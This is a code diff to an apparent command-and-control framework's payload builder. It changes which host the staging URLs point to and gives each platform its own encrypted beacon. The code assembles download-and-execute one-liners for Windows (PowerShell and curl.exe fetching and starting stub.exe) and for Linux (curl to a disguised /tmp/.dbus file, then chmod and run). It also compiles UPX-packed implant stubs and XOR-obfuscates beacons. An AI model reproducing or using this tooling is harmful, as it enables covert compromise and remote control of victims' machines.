@@ -534,6 +534,15 @@ class C2Builder:
             lhost = self.params["lhost"]
             lport = lport_param
 
+        # The stage URL must hit the address the C2 listeners actually bind
+        # on (c2_bind_address); payload lhost may point at a NIC the target
+        # never routes to. Tunnel mode keeps the tunnel domain.
+        stage_host = lhost
+        if not use_tunnel:
+            bind = str(load_payload().get("c2_bind_address", "") or "").strip()
+            if bind and bind not in ("0.0.0.0", "::", "*"):
+                stage_host = bind
+
         rhost = self.params.get("rhost", lhost)
         rport = str(self.params["rport"])
         listener = str(self.params["listener"])
@@ -586,9 +595,9 @@ class C2Builder:
         if choice == "1":
             payload = (
                 f"powershell -nop -c \"curl.exe -s --max-time 15 -o stub.exe "
-                f"{stage_proto}://{lhost}:{stage_port}/s/stub.exe; "
+                f"{stage_proto}://{stage_host}:{stage_port}/s/stub.exe; "
                 f"if (!(Test-Path stub.exe) -or (Get-Item stub.exe -ErrorAction SilentlyContinue).Length -eq 0) {{ "
-                f"curl.exe -k -s --max-time 15 -o stub.exe {protocol}://{lhost}:{lport}/s/stub.exe }}; "
+                f"curl.exe -k -s --max-time 15 -o stub.exe {protocol}://{stage_host}:{lport}/s/stub.exe }}; "
                 f"if (Test-Path stub.exe) {{ Start-Process -FilePath (Resolve-Path .\\stub.exe).Path }}\""
             )
             print_msg(payload)
@@ -597,11 +606,11 @@ class C2Builder:
         elif choice == "2":
             if use_ssl:
                 payload = (
-                    f"curl {curl_flags} {protocol}://{lhost}:{lport}/s/{line} -o /tmp/.dbus && "
+                    f"curl {curl_flags} {protocol}://{stage_host}:{lport}/s/{line} -o /tmp/.dbus && "
                     f"chmod +x /tmp/.dbus && /tmp/.dbus"
                 )
             else:
-                payload = f"""curl {protocol}://{lhost}:{lport}/s/stub -o /tmp/stub && \
+                payload = f"""curl {protocol}://{stage_host}:{lport}/s/stub -o /tmp/stub && \
 [ -s /tmp/stub ] && \
 chmod +x /tmp/stub && \
 /tmp/stub""".replace("            ", "")
@@ -847,7 +856,7 @@ chmod +x /tmp/stub && \
 
             with open("sessions/implant/stub_lin.c", "r") as f:
                 stub = f.read()
-            stub = _render_template(stub, {"lhost": lhost, "lport": lport})
+            stub = _render_template(stub, {"lhost": stage_host, "lport": lport})
             _write("sessions/stub.c", stub)
             self.cmd("gcc -o sessions/stub sessions/stub.c -lcurl && upx sessions/stub")
 
@@ -864,7 +873,7 @@ chmod +x /tmp/stub && \
             print_msg(_win_fetch(f"b{line}.exe"))
             with open("sessions/implant/stub.c", "r") as f:
                 stub = f.read()
-            stub = _render_template(stub, {"lhost": lhost, "lport": stage_port})
+            stub = _render_template(stub, {"lhost": stage_host, "lport": stage_port})
             _write("sessions/stub.c", stub)
             self.cmd(
                 "x86_64-w64-mingw32-gcc -o sessions/stub.exe sessions/stub.c -lwininet -ladvapi32 -s -Os -static -fno-stack-protector -lcrypt32 && upx sessions/stub.exe"
@@ -902,7 +911,7 @@ chmod +x /tmp/stub && \
         # --- Beacon encryption ---
         self.toastr(f"Encrypting beacon {binary}...", type="info")
         src_path = Path(self.sessions_dir) / binary
-        enc_path = Path(self.sessions_dir) / "beacon.enc"
+        enc_path = Path(self.sessions_dir) / f"beacon_{platform}.enc"
         try:
             data = src_path.read_bytes()
             xor_data = bytes([b ^ 0x33 for b in data])
@@ -950,7 +959,8 @@ chmod +x /tmp/stub && \
         _payloads_to_register = {
             line: f"/s/{binary}",
             "stub": "/s/stub",
-            "beacon.enc": "/s/beacon.enc",
+            "beacon_windows.enc": "/s/beacon_windows.enc",
+            "beacon_linux.enc": "/s/beacon_linux.enc",
             "r": "/s/r",
         }
         for short_name, target_path in _payloads_to_register.items():
